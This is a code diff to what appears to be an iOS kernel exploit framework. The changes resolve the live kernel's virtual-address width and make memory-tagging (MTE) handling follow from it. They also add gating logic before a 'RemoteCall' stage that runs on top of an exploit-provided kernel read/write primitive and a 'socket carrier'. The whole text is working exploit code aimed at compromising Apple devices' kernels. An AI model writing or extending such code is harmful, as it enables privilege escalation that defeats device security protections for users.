@@ -5,6 +5,7 @@
 
 #import "duo_milestone.h"
 #import "krw_private.h"
+#import "rc_layout.h"
 #import "../../../kexploit/terminus_backend.h"
 
 #import "offsets_24a94425.h"
@@ -141,11 +142,22 @@ static BOOL RCIsOldKernelVALayout(void) {
         target == KRWDuoRemoteCallTarget24A446Phone14Pro ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
+// Upstream derives the VA width from the live kernel base. Prefer that
+// resolved answer; the static target check above remains a fallback for probes
+// that run before the dynamic layout has been resolved.
+static uint32_t RCResolvedVABits(void) {
+    const RCDemoLayout *layout = RCDemoCurrentLayout();
+    if (layout && (layout->kernel_va_bits == 39 ||
+                   layout->kernel_va_bits == 42)) {
+        return layout->kernel_va_bits;
+    }
+    return RCIsOldKernelVALayout() ? 39 : 42;
+}
 static uint64_t RCVAMask(void) {
-    return RCIsOldKernelVALayout() ? 0x7fffffffffULL : kDuoVAMask;
+    return RCResolvedVABits() == 39 ? 0x7fffffffffULL : kDuoVAMask;
 }
 static uint64_t RCVASign(void) {
-    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+    return RCResolvedVABits() == 39 ? 0x4000000000ULL : kDuoVASign;
 }
 
 enum {
@@ -701,19 +713,7 @@ static BOOL RCIsKernelPointer(uint64_t value) {
 
 /* iPhone18,x / iPhone19,x and iPad17,x+ tag kernel heap memory (MTE). */
 static BOOL RCKernelUsesMTE(void) {
-    static dispatch_once_t once;
-    static BOOL usesMTE;
-    dispatch_once(&once, ^{
-        char machine[64] = {0};
-        size_t size = sizeof(machine);
-        if (sysctlbyname("hw.machine", machine, &size, NULL, 0) != 0) return;
-        if (strncmp(machine, "iPhone", 6) == 0) {
-            usesMTE = atoi(machine + 6) >= 18;
-        } else if (strncmp(machine, "iPad", 4) == 0) {
-            usesMTE = atoi(machine + 4) >= 17;
-        }
-    });
-    return usesMTE;
+    return RCResolvedVABits() == 42;
 }
 
 /* On MTE kernels a heap pointer keeps its logical tag in bits 59:56. Raw
@@ -11472,6 +11472,34 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
         return NO;
     }
     // The new KRW core always provides mapped kernel read/write.
+
+    // Upstream's dynamic resolver proves the live process/task/thread/IPC
+    // relationships from the kernelcache-derived PID-hash descriptor. On a
+    // 42-bit kernel RemoteCall must be Duo and must stay on the socket carrier:
+    // opening the old ANE bulk overlay can change an MTE tag before use.
+    NSString *layoutError = nil;
+    const BOOL kernel42 = (info.kernelBase >> 40) != 0xffffff;
+    if (!RCDemoResolveTarget(&layoutError)) {
+        if (kernel42) {
+            if (error) *error = RCError(69, [NSString stringWithFormat:
+                @"live RemoteCall layout did not resolve: %@",
+                layoutError ?: @"unknown error"]);
+            return NO;
+        }
+        RCLog(logger, @"RC DUO dynamic layout unavailable on 39-bit: %@",
+              layoutError ?: @"unknown error");
+    } else if (kernel42) {
+        if (RCDemoCurrentTarget() != RCDemoTargetDuo) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall did not resolve to the Duo layout");
+            return NO;
+        }
+        if (!krw_uses_socket_carrier()) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall requires the active socket carrier");
+            return NO;
+        }
+    }
 
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     NSError *operationError = nil;
